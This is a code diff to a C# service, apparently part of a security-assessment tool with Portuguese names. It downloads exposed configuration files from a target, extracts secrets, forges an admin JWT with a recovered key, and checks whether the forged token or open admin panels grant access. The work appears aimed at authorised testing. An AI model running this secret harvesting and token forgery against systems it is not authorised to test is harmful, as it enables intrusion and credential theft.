@@ -87,6 +87,7 @@ public class ExploracaoService(
 
         var cadeias = System.Text.Json.JsonSerializer.Deserialize<List<string>>(run.CadeiasJson ?? "[]") ?? [];
         var abertos = await aAchadoRepo.ListarPorAlvoAsync(alvo.Id, "Aberto", null);
+        abertos.AddRange(await aAchadoRepo.ListarPorAlvoAsync(alvo.Id, "Reincidente", null));
         var passos = new List<ExploracaoPasso>();
         var ordem = 0;
 
@@ -94,7 +95,9 @@ public class ExploracaoService(
 
         // Segredo exposto: baixa o arquivo vazado e classifica o que ele destrava.
         var segredos = new List<SegredoExtraido>();
-        var achadosSegredo = abertos.Where(a => a.Etapa == "Arquivos" && a.Cwe == "CWE-798").ToList();
+        var achadosSegredo = abertos
+            .Where(a => a.Etapa == "Arquivos" && a.Cwe is "CWE-798" or "CWE-538" && EhArquivoDeConfiguracao(a.Chave))
+            .ToList();
 
         if (cadeias.Contains(CadeiasExploracao.SegredoExposto) && achadosSegredo.Count > 0)
         {
@@ -102,7 +105,7 @@ public class ExploracaoService(
             {
                 if (aCt.IsCancellationRequested) break;
                 var caminho = achado.Chave.Split('|')[^1];
-                var resp = await ConsultasRede.GetAsync(baseUrl.TrimEnd('/') + "/" + caminho.TrimStart('/'));
+                var resp = await ConsultasRede.GetAsync(UrlDe(baseUrl, caminho));
                 var ok = resp.Status == HttpStatusCode.OK && resp.Corpo.Length > 0;
                 var extraidos = ok ? ExtratorSegredos.Extrair(resp.Corpo) : [];
 
@@ -139,20 +142,19 @@ public class ExploracaoService(
                 });
             else
             {
-                // O segredo está mascarado; usa a versão curta apenas para log, o valor real vem do arquivo.
-                var segredoReal = await RecuperarSegredoRealAsync(baseUrl, achadosSegredo, segredoJwt.Chave, aCt);
+                var segredoReal = string.IsNullOrWhiteSpace(segredoJwt.ValorBruto) ? null : segredoJwt.ValorBruto;
                 if (segredoReal == null)
                     passos.Add(new ExploracaoPasso
                     {
                         Cadeia = CadeiasExploracao.JwtForjado, Ordem = ++ordem,
                         Descricao = "Forjar token de Admin", Sucesso = false,
-                        Evidencia = "Não foi possível reler o valor real do segredo.", Impacto = "Info",
+                        Evidencia = "Segredo recuperado estava vazio.", Impacto = "Info",
                     });
                 else
                 {
                     var token = ForjadorJwt.Forjar(segredoReal);
-                    var semToken = await ConsultasRede.GetAsync(baseUrl.TrimEnd('/') + rota.Caminho);
-                    var comToken = await ConsultasRede.GetAsync(baseUrl.TrimEnd('/') + rota.Caminho, TimeSpan.FromSeconds(10), token);
+                    var semToken = await ConsultasRede.GetAsync(UrlDe(baseUrl, rota.Caminho));
+                    var comToken = await ConsultasRede.GetAsync(UrlDe(baseUrl, rota.Caminho), TimeSpan.FromSeconds(10), token);
 
                     var passou = semToken.Status is HttpStatusCode.Unauthorized or HttpStatusCode.Forbidden
                         && comToken.Status == HttpStatusCode.OK;
@@ -250,7 +252,7 @@ public class ExploracaoService(
             else
             {
                 var caminho = painel.Chave.Split('|')[0];
-                var resp = await ConsultasRede.GetAsync(baseUrl.TrimEnd('/') + caminho, TimeSpan.FromSeconds(10), null);
+                var resp = await ConsultasRede.GetAsync(UrlDe(baseUrl, caminho), TimeSpan.FromSeconds(10), null);
                 var aberto = resp.Status == HttpStatusCode.OK && resp.Corpo.Length > 200;
                 passos.Add(new ExploracaoPasso
                 {
@@ -267,26 +269,19 @@ public class ExploracaoService(
         await aRepo.ConcluirAsync(aRunId, "Concluido", Narrativa(passos), total, sucesso);
     }
 
-    private static async Task<string?> RecuperarSegredoRealAsync(
-        string aBaseUrl, List<Achado> aAchados, string aChave, CancellationToken aCt)
+    private static readonly string[] _extConfig =
+        [".env", ".json", ".config", ".yml", ".yaml", ".ini", ".xml", ".properties", ".toml"];
+
+    private static bool EhArquivoDeConfiguracao(string aChave)
     {
-        foreach (var achado in aAchados.Take(5))
-        {
-            if (aCt.IsCancellationRequested) break;
-            var caminho = achado.Chave.Split('|')[^1];
-            var resp = await ConsultasRede.GetAsync(aBaseUrl.TrimEnd('/') + "/" + caminho.TrimStart('/'));
-            if (resp.Status != HttpStatusCode.OK) continue;
-
-            var linha = resp.Corpo.Split('\n')
-                .FirstOrDefault(l => l.Contains(aChave, StringComparison.OrdinalIgnoreCase));
-            if (linha == null) continue;
-
-            var valor = linha[(linha.IndexOf(aChave, StringComparison.OrdinalIgnoreCase) + aChave.Length)..]
-                .TrimStart('=', ':', ' ', '"', '\'').TrimEnd('"', '\'', '\r', ',', ';');
-            if (valor.Length >= 8) return valor;
-        }
-        return null;
+        var caminho = aChave.Split('|')[^1].Split('?')[0].ToLowerInvariant();
+        return caminho.Contains(".env") || _extConfig.Any(caminho.EndsWith);
     }
+
+    private static string UrlDe(string aBaseUrl, string aCaminho) =>
+        aCaminho.StartsWith("http", StringComparison.OrdinalIgnoreCase)
+            ? aCaminho
+            : aBaseUrl.TrimEnd('/') + "/" + aCaminho.TrimStart('/');
 
     private static string Narrativa(List<ExploracaoPasso> aPassos)
     {
